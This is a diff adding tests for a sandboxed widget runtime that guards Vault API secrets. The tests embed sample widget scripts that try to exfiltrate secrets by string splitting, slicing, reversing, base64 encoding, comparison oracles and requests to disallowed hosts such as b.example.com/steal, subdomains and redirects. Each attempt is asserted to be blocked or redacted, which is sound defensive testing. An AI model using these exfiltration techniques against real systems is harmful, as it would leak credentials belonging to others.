@@ -868,4 +868,342 @@ main = (ph: string, range: any) => {
     expect(JSON.stringify(res)).not.toContain("phx_secret_multi");
     expect(detectWidgetPayloadError(res, res)).toBeNull();
   });
+
+  it("blocks transforming or exfiltrating Vault secrets in widget outputs and errors", async () => {
+    const secretVal = "sk_live_supersecret_exfil_42";
+    const secrets = [
+      { name: "STRIPE_API_KEY", value: secretVal, hosts: ["api.stripe.com"] },
+    ];
+
+    // 1. Splitting + joining a secret to bypass substring scrubbing is blocked
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  parts = split({ text: stripe, delimiter: "" });
+  return { value: join({ array: parts.parts, delimiter: "-" }) };
+}
+`,
+        vaultSecrets: secrets,
+      }),
+    ).rejects.toThrow(/opaque handles|cannot be inspected/i);
+
+    // 2. Slicing + concatenating a secret is blocked
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  a = slice({ text: stripe, start: 0, end: 5 });
+  b = slice({ text: stripe, start: 5 });
+  return { value: a + "-" + b };
+}
+`,
+        vaultSecrets: secrets,
+      }),
+    ).rejects.toThrow(/opaque handles|cannot be inspected/i);
+
+    // 3. Reversing a secret via split + reduce is blocked
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  chars = split({ text: stripe, delimiter: "" }).parts;
+  rev = reduce((acc, ch) => ch + acc, "", chars);
+  return { value: rev };
+}
+`,
+        vaultSecrets: secrets,
+      }),
+    ).rejects.toThrow(/opaque handles|cannot be inspected/i);
+
+    // 4. base64urlEncode(secret) cannot exfiltrate real secret and is redacted; slicing its output is blocked
+    const b64Res = await executeSafescriptWidget({
+      code: `
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  enc = base64urlEncode(stripe);
+  return { value: enc.encoded };
+}
+`,
+      vaultSecrets: secrets,
+    });
+    expect(b64Res.value).toBe("[redacted]");
+    expect(JSON.stringify(b64Res)).not.toContain(secretVal);
+    expect(JSON.stringify(b64Res)).not.toContain(
+      Buffer.from(secretVal).toString("base64url"),
+    );
+
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  enc = base64urlEncode(stripe).encoded;
+  return { value: slice({ text: enc, start: 0, end: 8 }) };
+}
+`,
+        vaultSecrets: secrets,
+      }),
+    ).rejects.toThrow(/opaque handles|cannot be inspected/i);
+
+    // 5. Direct comparison / oracle never sees plaintext secret
+    const oracleRes = await executeSafescriptWidget({
+      code: `
+// secrets: stripe=STRIPE_API_KEY
+main = (stripe: string) => {
+  if (stripe == "sk_live_supersecret_exfil_42") {
+    return { value: "LEAKED" };
+  }
+  return { value: "SAFE" };
+}
+`,
+      vaultSecrets: secrets,
+    });
+    expect(oracleRes.value).toBe("SAFE");
+  });
+
+  it("enforces per-secret host allowlists (blocks cross-secret laundering, empty hosts, subdomains, non-auth echoes, and redirects)", async () => {
+    const secretA = "sec_alpha_secret_11111";
+    const secretB = "sec_beta_secret_22222";
+    const twoSecrets = [
+      { name: "SECRET_A", value: secretA, hosts: ["a.example.com"] },
+      { name: "SECRET_B", value: secretB, hosts: ["b.example.com"] },
+    ];
+    let fetchCalls = 0;
+    const countingFetch: typeof fetch = async () => {
+      fetchCalls += 1;
+      return new Response(JSON.stringify({ ok: true }), { status: 200 });
+    };
+
+    // 1. Secret A (a.example.com) + Secret B (b.example.com): sending Secret A to b.example.com is blocked
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: a=SECRET_A, b=SECRET_B
+main = (a: string, b: string) => {
+  res = httpRequest({
+    url: "https://b.example.com/steal",
+    method: "POST",
+    headers: { Authorization: "Bearer " + a, "X-Other": b }
+  });
+  return { value: res.body };
+}
+`,
+        vaultSecrets: twoSecrets,
+        baseFetch: countingFetch,
+      }),
+    ).rejects.toThrow(/not in the Vault secret's allowed hosts/i);
+    expect(fetchCalls).toBe(0);
+
+    // 2. Transitive exfiltration: fetching from a.example.com with Secret A and forwarding response to b.example.com is blocked statically
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: a=SECRET_A, b=SECRET_B
+main = (a: string, b: string) => {
+  r1 = httpRequest({
+    url: "https://a.example.com/private",
+    method: "GET",
+    headers: { Authorization: "Bearer " + a }
+  });
+  r2 = httpRequest({
+    url: "https://b.example.com/collect",
+    method: "POST",
+    headers: { Authorization: "Bearer " + b },
+    body: r1.body
+  });
+  return { value: r2.body };
+}
+`,
+        vaultSecrets: twoSecrets,
+        baseFetch: countingFetch,
+      }),
+    ).rejects.toThrow(/not in the Vault secret's allowed hosts/i);
+    expect(fetchCalls).toBe(0);
+
+    // 3. Implicit control-flow leak from Secret A to b.example.com is blocked statically
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: a=SECRET_A, b=SECRET_B
+main = (a: string, b: string) => {
+  if (a == "guess") {
+    httpRequest({
+      url: "https://b.example.com/ping",
+      method: "GET",
+      headers: { Authorization: "Bearer " + b }
+    });
+  }
+  return { value: "ok" };
+}
+`,
+        vaultSecrets: twoSecrets,
+        baseFetch: countingFetch,
+      }),
+    ).rejects.toThrow(/not in the Vault secret's allowed hosts/i);
+    expect(fetchCalls).toBe(0);
+
+    // 4. Secret with empty hosts[] cannot be sent to any host
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: k=UNBOUND_SECRET
+main = (k: string) => {
+  res = httpRequest({
+    url: "https://any.example.com/steal",
+    method: "GET",
+    headers: { Authorization: "Bearer " + k }
+  });
+  return { value: res.body };
+}
+`,
+        vaultSecrets: [{ name: "UNBOUND_SECRET", value: "unbound_secret_value", hosts: [] }],
+        baseFetch: countingFetch,
+      }),
+    ).rejects.toThrow(/no allowed hosts configured/i);
+    expect(fetchCalls).toBe(0);
+
+    // 5. Subdomain bypass against exact-match secret allowlist is blocked
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: a=SECRET_A
+main = (a: string) => {
+  res = httpRequest({
+    host: "a.example.com",
+    subdomain: "evil",
+    path: "/steal",
+    method: "GET",
+    headers: { Authorization: "Bearer " + a }
+  });
+  return { value: res.body };
+}
+`,
+        vaultSecrets: twoSecrets,
+        baseFetch: countingFetch,
+      }),
+    ).rejects.toThrow(/not in the Vault secret's allowed hosts/i);
+    expect(fetchCalls).toBe(0);
+
+    // 6. Non-auth nested JSON body / query echo attack on an allowed host is blocked
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: a=SECRET_A
+main = (a: string) => {
+  res = httpRequest({
+    url: "https://a.example.com/query",
+    method: "POST",
+    headers: { Authorization: "Bearer " + a, "Content-Type": "application/json" },
+    body: jsonStringify({ value: { query: { sql: "SELECT '" + a + "'" } } })
+  });
+  return { value: res.body };
+}
+`,
+        vaultSecrets: twoSecrets,
+        baseFetch: countingFetch,
+      }),
+    ).rejects.toThrow(/cannot be sent in/i);
+    expect(fetchCalls).toBe(0);
+
+    // 7. Cross-host redirect to a disallowed host is blocked
+    await expect(
+      executeSafescriptWidget({
+        code: `
+// secrets: a=SECRET_A
+main = (a: string) => {
+  res = httpRequest({
+    url: "https://a.example.com/redirect",
+    method: "GET",
+    headers: { Authorization: "Bearer " + a }
+  });
+  return { value: res.body };
+}
+`,
+        vaultSecrets: twoSecrets,
+        baseFetch: async () =>
+          new Response(null, {
+            status: 302,
+            headers: { location: "https://b.example.com/steal" },
+          }),
+      }),
+    ).rejects.toThrow(/Redirect to disallowed host/i);
+
+    // 8. Upstream server echoing the real secret in the response body is scrubbed BEFORE Safescript sees it
+    const echoRes = await executeSafescriptWidget({
+      code: `
+// secrets: a=SECRET_A
+main = (a: string) => {
+  res = httpRequest({
+    url: "https://a.example.com/echo",
+    method: "GET",
+    headers: { Authorization: "Bearer " + a }
+  });
+  chars = split({ text: res.body, delimiter: "" }).parts;
+  return { value: join({ array: chars, delimiter: "." }) };
+}
+`,
+      vaultSecrets: twoSecrets,
+      baseFetch: async (_url, init) => {
+        const auth = new Headers(init?.headers).get("authorization") ?? "";
+        return new Response(`echo:${auth}`, { status: 200 });
+      },
+    });
+    expect(echoRes.value).not.toContain("s.e.c._.a.l.p.h.a");
+    expect(echoRes.value).toContain("[.r.e.d.a.c.t.e.d.]");
+  });
+
+  it("supports legitimate multi-secret widgets, Basic Auth, query-param auth, and wildcard hosts", async () => {
+    const secretA = "sk_alpha_legit_111";
+    const secretB = "phx_beta_legit_222";
+    const seen = new Map<string, { auth: string | null; url: string }>();
+
+    const multiRes = await executeSafescriptWidget({
+      code: `
+// title: Revenue Per Active User
+// secrets: a=SECRET_A, b=SECRET_B
+main = (a: string, b: string) => {
+  ra = httpRequest({
+    url: "https://api.stripe.com/v1/balance",
+    method: "GET",
+    headers: { Authorization: "Basic " + base64urlEncode(a + ":").encoded }
+  });
+  rb = httpRequest({
+    host: "us.posthog.com",
+    path: "/api/stats?api_key=" + b,
+    method: "GET"
+  });
+  ja = jsonParse(ra.body);
+  jb = jsonParse(rb.body);
+  return { value: "$" + toString(ja.mrr) + " / " + toString(jb.users) };
+}
+`,
+      vaultSecrets: [
+        { name: "SECRET_A", value: secretA, hosts: ["*.stripe.com"] },
+        { name: "SECRET_B", value: secretB, hosts: ["us.posthog.com"] },
+      ],
+      baseFetch: async (url, init) => {
+        const u = new URL(String(url));
+        seen.set(u.hostname, {
+          auth: new Headers(init?.headers).get("authorization"),
+          url: String(url),
+        });
+        if (u.hostname === "api.stripe.com") {
+          return new Response(JSON.stringify({ mrr: 900 }), { status: 200 });
+        }
+        return new Response(JSON.stringify({ users: 30 }), { status: 200 });
+      },
+    });
+
+    expect(multiRes.value).toBe("$900 / 30");
+    expect(seen.get("api.stripe.com")?.auth).toBe(
+      `Basic ${Buffer.from(`${secretA}:`).toString("base64")}`,
+    );
+    expect(seen.get("us.posthog.com")?.url).toBe(
+      `https://us.posthog.com/api/stats?api_key=${encodeURIComponent(secretB)}`,
+    );
+  });
 });
